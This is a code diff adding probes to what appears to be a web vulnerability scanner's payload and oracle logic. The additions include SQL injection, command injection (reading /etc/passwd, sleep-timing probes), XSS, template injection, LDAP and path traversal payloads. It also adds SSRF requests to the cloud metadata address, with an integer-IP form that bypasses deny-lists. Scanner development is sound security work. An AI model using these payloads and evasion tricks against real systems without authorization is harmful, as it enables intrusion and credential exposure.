@@ -73,14 +73,17 @@ BOOL_PAIRS = (("sqli_bool_true", "sqli_bool_false"),
               # Evasion pairs (balanced): double-quoted string contexts and
               # WAFs that block the plain-space OR form.
               ("sqli_dq_true", "sqli_dq_false"),
-              ("sqli_cmt_true", "sqli_cmt_false"))
+              ("sqli_cmt_true", "sqli_cmt_false"),
+              # CASE-WHEN evasion pair: avoids the AND/OR keyword shapes
+              # WAFs pattern-match; adjudicated like every boolean pair.
+              ("sqli_case_true", "sqli_case_false"))
 BOOL_TRUE_IDS = {pair[0] for pair in BOOL_PAIRS}
 BOOL_FALSE_IDS = {pair[1] for pair in BOOL_PAIRS}
 
 # Blind command probes share the SQLi time oracle (median baseline +
 # repeated probes must all clear the threshold).
 TIME_PROBE_IDS = {"sqli_time", "sqli_time_pg", "sqli_time_mssql",
-                  "cmd_time_posix", "cmd_time_win"}
+                  "cmd_time_posix", "cmd_time_win", "cmd_time_ifs"}
 
 # Known-file disclosure oracles: probe_id -> (content marker, reason).
 # Fires only when the marker appears in the probe response but not the
@@ -88,7 +91,20 @@ TIME_PROBE_IDS = {"sqli_time", "sqli_time_pg", "sqli_time_mssql",
 FILE_ORACLES = {
     "traversal_passwd": ("root:", "passwd_disclosure"),
     "traversal_winini": ("[extensions]", "winini_disclosure"),
+    "traversal_abs": ("root:", "passwd_disclosure"),
     "xxe_file": ("root:", "xxe_file_disclosure"),
+    "cmd_cat_passwd": ("root:", "command_output_disclosure"),
+}
+
+# Cloud metadata content markers: if the target's SSRF fetch reached a
+# link-local metadata service, its listing/error text contains these.
+# None of them can appear by merely echoing our payload value.
+SSRF_ORACLES = {
+    "ssrf_metadata": ("ami-id", "instance-id", "iam/security-credentials",
+                      "AccessDenied", "Metadata-Flavor"),
+    "ssrf_metadata_int": ("ami-id", "instance-id",
+                          "iam/security-credentials", "AccessDenied",
+                          "Metadata-Flavor"),
 }
 
 # SSTI oracles: probe_id -> (expected result, source expressions). The
@@ -101,6 +117,9 @@ SSTI_ORACLES = {
     "ssti_jinja_sq": ("64", ("8*8", "8 * 8")),
     "ssti_jinja_str": ("7777777", ("7*'7'", '7* "7"')),
     "ssti_dollar": ("49", ("${7*7}", "7*7")),
+    "ssti_velocity": ("49", ("#set($x=7*7)$x", "7*7")),
+    "ssti_smarty": ("49", ("{7*7}", "7*7")),
+    "ssti_razor": ("49", ("@(7*7)", "7*7")),
 }
 
 _SENSITIVE_KEY_RE = re.compile(r"(?i)(pass|secret|token|api[_-]?key|credential)")
@@ -451,6 +470,11 @@ class VulnResearchEngine:
                     {"id": "xss_details",
                      "value": f"<details open ontoggle=alert(1)>{marker}"
                               f"</details>"},
+                    {"id": "xss_iframe_srcdoc",
+                     "value": "<iframe srcdoc='<svg onload=alert(1)>' >"
+                              f"{marker}</iframe>"},
+                    {"id": "xss_body_onload",
+                     "value": f"<body onload=alert(1)>{marker}</body>"},
                 ]
             return out
         if vuln_class == "sqli":
@@ -482,6 +506,12 @@ class VulnResearchEngine:
                      "value": f"{marker}'/**/OR/**/1=1-- -"},
                     {"id": "sqli_cmt_false",
                      "value": f"{marker}'/**/OR/**/1=2-- -"},
+                    {"id": "sqli_case_true",
+                     "value": f"{marker}' AND CASE WHEN 1=1 THEN 1 "
+                              f"ELSE 0 END-- -"},
+                    {"id": "sqli_case_false",
+                     "value": f"{marker}' AND CASE WHEN 1=2 THEN 1 "
+                              f"ELSE 0 END-- -"},
                     # UNION column-count error oracle (SELECT NULL only,
                     # never extracts data).
                     {"id": "sqli_union_error",
@@ -512,6 +542,11 @@ class VulnResearchEngine:
                 # defeat pages that merely contain the literal 49.
                 out.append({"id": "ssti_jinja_sq", "value": "{{8*8}}"})
                 out.append({"id": "ssti_jinja_str", "value": "{{7*'7'}}"})
+                # Remaining mainstream engines from the OWASP/PATT matrix.
+                out.append({"id": "ssti_velocity",
+                            "value": "#set($x=7*7)$x"})
+                out.append({"id": "ssti_smarty", "value": "{7*7}"})
+                out.append({"id": "ssti_razor", "value": "@(7*7)"})
             return out
         if vuln_class == "nosql":
             out = [
@@ -538,19 +573,37 @@ class VulnResearchEngine:
                 out.append({"id": "ldap_admin", "value": f"{marker}admin)(&)"})
                 out.append({"id": "ldap_exists",
                             "value": f"{marker}*)(objectClass=*)"})
+                # Blind boolean pair: a wildcard filter that widens the
+                # search returns entries (body differs from the empty
+                # baseline); the nonexistent-cn twin matches nothing.
+                out.append({"id": "ldap_bool_true",
+                            "value": f"{marker}*)(cn=*)"})
+                out.append({"id": "ldap_bool_false",
+                            "value": f"{marker}*)(cn={marker}nonexistent)"})
             return out
         if vuln_class == "command":
-            out = [{"id": "cmd_semicolon", "value": f";{marker};"}]
+            out = [{"id": "cmd_semicolon", "value": f";{marker};"},
+                   # Alternate separators for shells/filters that strip
+                   # only the semicolon form.
+                   {"id": "cmd_amp", "value": f"&{marker}&"},
+                   {"id": "cmd_pipe", "value": f"|{marker}"}]
             if level == "balanced":
                 out.append({"id": "cmd_subshell", "value": f"$({marker})"})
-                # Blind timing probes (POSIX + Windows): adjudicated by the
-                # repeated elapsed-time oracle, no output reflection needed.
+                # Read-only output proof: cat via input redirection needs
+                # no space, and the passwd root: line is the oracle.
+                out.append({"id": "cmd_cat_passwd",
+                            "value": ";cat</etc/passwd;"})
+                # Blind timing probes (POSIX + Windows + $IFS no-space):
+                # adjudicated by the repeated elapsed-time oracle, no
+                # output reflection needed.
                 delay = self._delay_literal()
                 out.append({"id": "cmd_time_posix",
                             "value": f";sleep {delay};"})
                 out.append({"id": "cmd_time_win",
                             "value": f"& ping -n {int(float(delay)) + 1} "
                                      f"127.0.0.1 >nul &"})
+                out.append({"id": "cmd_time_ifs",
+                            "value": ";sleep${IFS}" + delay + ";"})
                 oob_host = self._oob_host()
                 if oob_host:
                     out.append({"id": "cmd_oob",
@@ -567,6 +620,13 @@ class VulnResearchEngine:
                 out.append({"id": "xxe_file",
                             "value": '<!DOCTYPE x [<!ENTITY xxe SYSTEM '
                                      '"file:///etc/passwd">]><x>&xxe;</x>'})
+                # Declaration-carrying variant for parsers that require
+                # the XML prolog before honoring the internal subset.
+                out.append({"id": "xxe_decl",
+                            "value": '<?xml version="1.0" encoding="UTF-8" '
+                                     'standalone="yes"?>'
+                                     f'<!DOCTYPE x [<!ENTITY xxe "{marker}">]>'
+                                     "<x>&xxe;</x>"})
             oob_host = self._oob_host()
             if oob_host:
                 out.append({"id": "xxe_oob",
@@ -587,6 +647,14 @@ class VulnResearchEngine:
                             "value": f"//{host}/"})
                 out.append({"id": "ssrf_https",
                             "value": f"https://{host}/"})
+                # Cloud metadata reachability (read-only GET the *target*
+                # makes): dotted form, plus the integer-IP form that
+                # bypasses regex deny-lists looking for 169.254.169.254.
+                out.append({"id": "ssrf_metadata",
+                            "value": "http://169.254.169.254"
+                                     "/latest/meta-data/"})
+                out.append({"id": "ssrf_metadata_int",
+                            "value": "http://2852039166/latest/meta-data/"})
             return out
         if vuln_class == "upload":
             out = [{"id": "upload_marker", "value": marker,
@@ -610,6 +678,11 @@ class VulnResearchEngine:
                             "value": f"..%252f..%252f..%252f{marker}"})
                 out.append({"id": "traversal_winini",
                             "value": "..%2f..%2f..%2f..%2fwindows%2fwin.ini"})
+                # Backslash separators (Windows stacks that treat only
+                # os.sep) and the absolute-path form (root: oracle).
+                out.append({"id": "traversal_backslash",
+                            "value": "..\\..\\..\\" + marker})
+                out.append({"id": "traversal_abs", "value": "/etc/passwd"})
             return out
         if vuln_class == "redirect":
             collaborator = str(self._conf("collaborator_domain", "") or "")
@@ -832,6 +905,24 @@ class VulnResearchEngine:
                 if (expected in body and expected not in _body(baseline)
                         and not any(e in body for e in exprs)):
                     triggered, reason = True, "template_eval_marker"
+        elif vuln_class == "ssrf" and probe_id in SSRF_ORACLES:
+            markers = SSRF_ORACLES[probe_id]
+            base_body = _body(baseline)
+            if (any(m in body for m in markers)
+                    and not any(m in base_body for m in markers)):
+                triggered, reason = True, "cloud_metadata_disclosure"
+        elif vuln_class == "ldap":
+            if probe_id.startswith("ldap_bool"):
+                # Blind pair: the wildcard twin widens the search (entries
+                # returned, input not echoed); the nonexistent twin looks
+                # like the empty baseline. Status must stay put.
+                if (not diff["status_changed"] and not marker_seen
+                        and (diff["body_changed"]
+                             or diff["length_changed"])):
+                    triggered, reason = True, "boolean_differential"
+            elif marker_seen and (diff["body_changed"] or
+                                  diff["length_changed"]):
+                triggered, reason = True, "marker_reflected_differential"
         elif vuln_class == "nosql":
             if probe_id.startswith("nosql_") and (
                     diff["location_changed"]
@@ -853,8 +944,11 @@ class VulnResearchEngine:
             if marker_seen and (diff["body_changed"] or
                                 diff["length_changed"]):
                 triggered, reason = True, "upload_metadata_reflected"
-        else:
-            # xxe, ssrf: marker reflection + diff
+        elif vuln_class == "xxe":
+            # Marker reflection + diff. SSRF deliberately has no such
+            # fallback: a reflected URL proves nothing about a fetch, so
+            # ssrf probes fire only via the metadata oracle above or an
+            # OOB callback appended by scan().
             if marker_seen and (diff["body_changed"] or
                                 diff["length_changed"] or
                                 diff["status_changed"]):
